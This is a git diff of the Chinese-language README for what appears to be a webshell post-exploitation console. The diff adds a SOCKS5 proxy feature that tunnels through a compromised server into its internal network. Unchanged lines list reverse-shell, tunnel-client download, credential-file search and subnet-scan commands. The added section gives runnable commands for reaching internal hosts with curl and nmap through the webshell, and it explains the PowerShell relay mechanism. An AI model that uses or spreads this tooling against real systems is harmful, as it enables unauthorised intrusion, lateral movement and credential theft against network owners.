@@ -50,6 +50,8 @@ tools               检测目标机可用工具
 revshell <lhost> <lport>  反向 shell
 fetch <url>         下载隧道客户端
 scan <子网> [端口]   内网存活主机扫描
+socks5 [地址] [端口]  启动本地 SOCKS5 代理（经 WebShell 转发内网）
+socks5-stop         停止 SOCKS5 代理
 exit                退出
 ```
 
@@ -69,4 +71,25 @@ python run.py http://target.com/shell.php --cmd "whoami"
 | 数据库 | 命令行 `mysql`/`mysqldump`，支持连接/查询/导出 |
 | 凭据搜索 | 扫描 config.php / wp-config.php / .env / web.config |
 | 端口转发 | 反向 shell、chisel 客户端下发、certutil 下载 |
+| SOCKS5 代理 | 本地起 SOCKS5，经 WebShell 转发到目标内网（PowerShell/bash 中转） |
 | 内网扫描 | PowerShell Test-NetConnection 扫存活主机 |
+
+## SOCKS5 代理使用
+
+```bash
+# 在控制台内启动（默认 127.0.0.1:1080）
+webshell> socks5 127.0.0.1 1080
+
+# 另一终端用 curl 访问目标内网
+curl --socks5 127.0.0.1:1080 http://10.0.0.5/
+
+# 或用 proxychains 跑 nmap
+proxychains4 nmap -sT -Pn 10.0.0.5
+
+# 停止
+webshell> socks5-stop
+```
+
+原理：本地 SOCKS5 服务器接收客户端 CONNECT 请求，解析目标地址，
+通过 WebShell 在目标机上用 PowerShell 的 `TcpClient` 建立到内网目标的 TCP 连接，
+以 base64 双向中转数据。RFC 1928 协议完整实现（握手/地址解析/CONNECT/数据中继）。
